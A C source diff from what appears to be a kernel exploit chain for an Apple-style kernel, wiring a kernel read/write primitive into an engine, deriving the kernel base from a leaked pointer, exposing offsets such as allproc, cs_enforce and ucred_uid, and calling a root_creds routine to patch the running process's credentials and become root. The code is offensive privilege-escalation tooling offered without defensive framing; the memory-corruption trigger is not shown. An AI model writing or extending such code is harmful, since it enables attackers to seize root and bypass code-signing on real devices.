@@ -259,13 +259,36 @@ static int run_sweep(int use_canary) {
 }
 
 /* ---------------------------------------------------------------- chain */
-static bool kread_stub(void *ctx, uint64_t a, void *b, size_t n) {
-    (void)ctx; (void)a; (void)b; (void)n;
-    return false;
+/* The primitive slot. Until the trigger lands, this stays empty and every
+ * JS-visible kernel call reports "no primitive" instead of pretending. */
+static struct krw g_krw_slot;
+static int g_krw_ready;
+static uint64_t g_leak;
+
+struct krw *eng_krw(void) { return g_krw_ready ? &g_krw_slot : NULL; }
+
+void eng_install_krw(struct krw *k) {
+    if (!k) return;
+    g_krw_slot = *k;
+    g_krw_ready = 1;
 }
-static bool kwrite_stub(void *ctx, uint64_t a, const void *b, size_t n) {
-    (void)ctx; (void)a; (void)b; (void)n;
-    return false;
+
+void eng_set_leak(uint64_t leak) { g_leak = leak; }
+
+uint64_t eng_kbase(void) {
+    if (!g_krw_ready || !g_leak) return 0;
+    return ktext_base(&g_krw_slot, g_leak, 0x4000);
+}
+
+int eng_offsets_get(const char *key, uint64_t *out) {
+    if (!g_have_offsets || !key || !out) return -1;
+    if (!strcmp(key, "allproc")) *out = g_offsets.allproc;
+    else if (!strcmp(key, "cs_enforce")) *out = g_offsets.cs_enforce;
+    else if (!strcmp(key, "proc_pid")) *out = g_offsets.proc_pid;
+    else if (!strcmp(key, "proc_ucred")) *out = g_offsets.proc_ucred;
+    else if (!strcmp(key, "ucred_uid")) *out = g_offsets.ucred_uid;
+    else return -1;
+    return 0;
 }
 
 /* ---------------------------------------------------------------- entry */
@@ -310,10 +333,22 @@ int eng_run(const char *mode) {
             logf_("refusing: no offsets for this build");
             return 1;
         }
-        struct krw k = { kread_stub, kwrite_stub, NULL };
-        uint64_t base = ktext_base(&k, 0, 0);
-        logf_("ktext scan with null primitive -> 0x%llx", (unsigned long long)base);
-        logf_("install krw, then: root_creds / amfi_patch");
+        uint64_t base = eng_kbase();
+        if (!base) {
+            logf_("no primitive installed — kernel.base() is null");
+            logf_("offsets loaded: allproc=0x%llx ucred_uid=0x%llx",
+                  (unsigned long long)g_offsets.allproc,
+                  (unsigned long long)g_offsets.ucred_uid);
+            return 0;
+        }
+        logf_("kbase 0x%llx", (unsigned long long)base);
+        uint64_t cred = 0;
+        if (root_creds(eng_krw(), &g_offsets, base, (uint32_t)getpid(), &cred)) {
+            logf_("cred patched at 0x%llx", (unsigned long long)cred);
+            logf_("uid now %d", getuid());
+        } else {
+            logf_("creds walk failed");
+        }
         return 0;
     }
     logf_("unknown mode: %s", mode);
